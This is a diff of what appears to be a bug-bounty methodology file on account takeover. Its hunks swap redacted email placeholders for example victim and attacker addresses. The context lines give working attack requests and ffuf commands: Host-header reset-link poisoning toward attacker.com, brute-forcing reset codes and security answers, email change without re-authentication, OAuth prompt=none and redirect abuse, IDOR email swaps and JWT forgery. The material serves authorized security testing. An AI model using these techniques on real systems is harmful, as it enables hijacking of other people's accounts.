@@ -21,7 +21,7 @@ X-Host: attacker.com
 X-Forwarded-Server: attacker.com
 # OR dual-Host smuggling:  Host: target.com\r\nHost: attacker.com
 
-email=<EMAIL-REDACTED>
+email=victimB@company.com
 ```
 The reset mailer builds the link from the request Host header → link points to `attacker.com/reset?token=XXXX`. **Confirmation = OOB, not response-based:** point the header at a Burp Collaborator / unique DNS name and read the actual email (use a controlled victim B inbox you own for the test). If the token only appears in the email body that lands at your Collaborator host, you have proof.
 **False-positive killer:** many apps put `attacker.com` in the email but the actual link domain is server-pinned — read the email, do not infer from the reflected header.
@@ -40,7 +40,7 @@ Also test reset pages that 302 to an open redirect carrying the token in the URL
 # 6-digit numeric OTP-style reset code, no rate limit:
 ffuf -u "https://target.com/api/reset/verify" -X POST \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","code":"FUZZ"}' \
+  -d '{"email":"victimB@company.com","code":"FUZZ"}' \
   -w <(seq -w 000000 999999) -mc 200 -fr "invalid" -t 5
 # time-based tokens: capture 5 tokens, diff — md5(timestamp)/sequential int = predictable
 ```
@@ -58,7 +58,7 @@ Cross:   does B's token reset A's password if you swap the userid/email param? =
 ```bash
 PUT /api/user/email HTTP/1.1
 Cookie: session=ATTACKER_A_SESSION
-{"new_email":"<EMAIL-REDACTED>"}     # no current_password, no OTP, no email-confirm
+{"new_email":"attacker@evil.com"}     # no current_password, no OTP, no email-confirm
 ```
 If the change takes effect with no current-password challenge and no confirm-link to the OLD address, trigger password reset → reset lands at attacker mailbox → ATO. The strongest variant skips even the new-address confirmation. Branded pattern: account-link / email-change → ATO via missing re-auth.
 
@@ -99,7 +99,7 @@ A no-step-up password-change endpoint is the **persistence multiplier**: cookie 
 # Security answers are low-entropy and often unthrottled. Brute the recovery-answer endpoint:
 ffuf -u "https://target.com/account/recover/answer" -X POST \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","question":"pet","answer":"FUZZ"}' \
+  -d '{"email":"victimB@company.com","question":"pet","answer":"FUZZ"}' \
   -w common-answers.txt -mc 200 -fr "incorrect" -t 5
 # also test: answers returned/echoed in /api/me or recovery page source (client-side check)
 # and: question itself reveals PII the answer to which is OSINT-able (mother maiden, first school)
@@ -266,7 +266,7 @@ Cross-tenant attacks exploit trust relationships between Azure AD tenants and mu
 ### Attack 1: prompt=none silent auth abuse
 ```bash
 # If an app allows multi-tenant authentication, prompt=none skips the login UI:
-GET /oauth/authorize?response_type=code&client_id=xxx&redirect_uri=https://app.com/cb&prompt=none&login_hint=<EMAIL-REDACTED>&domain_hint=organizations
+GET /oauth/authorize?response_type=code&client_id=xxx&redirect_uri=https://app.com/cb&prompt=none&login_hint=victim@victim-tenant.com&domain_hint=organizations
 
 # If the user has an existing session with the app → code issued silently
 # If prompt=none is accepted by the authorization server but the user ISN'T logged in →
@@ -355,7 +355,7 @@ All 4 tests verify the ATO hunting methodology is properly documented.
 
 ## Related Skills & Chains
 
-- **`hunt-idor`** — The most reliable ATO primitive that needs no email control and no race. Chain primitive: `PATCH /api/users/{victimB_uid}` with attacker-A session + victim UID + `{"email":"<EMAIL-REDACTED>"}` → trigger password reset → reset email arrives at attacker → full ATO, zero victim interaction (Path 5 + IDOR = Critical).
+- **`hunt-idor`** — The most reliable ATO primitive that needs no email control and no race. Chain primitive: `PATCH /api/users/{victimB_uid}` with attacker-A session + victim UID + `{"email":"attacker@evil.com"}` → trigger password reset → reset email arrives at attacker → full ATO, zero victim interaction (Path 5 + IDOR = Critical).
 - **`hunt-mfa-bypass`** — Path 7 is only Critical if it also bypasses MFA. Chain primitive: password-change endpoint accepts a new password with no current-password challenge AND no MFA step-up → cookie theft (XSS / token leak) + login timing oracle → set new password from the stolen cookie → MFA-less ATO from any IP/device.
 - **`hunt-oauth`** — Path 9 lives here. Chain primitive: `redirect_uri` validation accepts subdomain match (`*.target.com`) + `hunt-subdomain` reveals a dangling CNAME on `staging.target.com` → claim it on Heroku/S3 → host an OAuth callback → victim clicks the crafted authorize URL → code lands on the attacker subdomain → exchange for token → ATO. Always JSON-parse OAuth error bodies; never substring-match `access_token`.
 - **`hunt-api-misconfig`** — Path 6 (JWT) detail lives here too: alg:none, RS256→HS256 key confusion (sign with the JWKS public key as the HMAC secret), `kid` path-traversal / SQLi, and weak-secret cracking (`hashcat -m 16500`). Load it together with this skill for the JWK→PEM conversion mechanics.
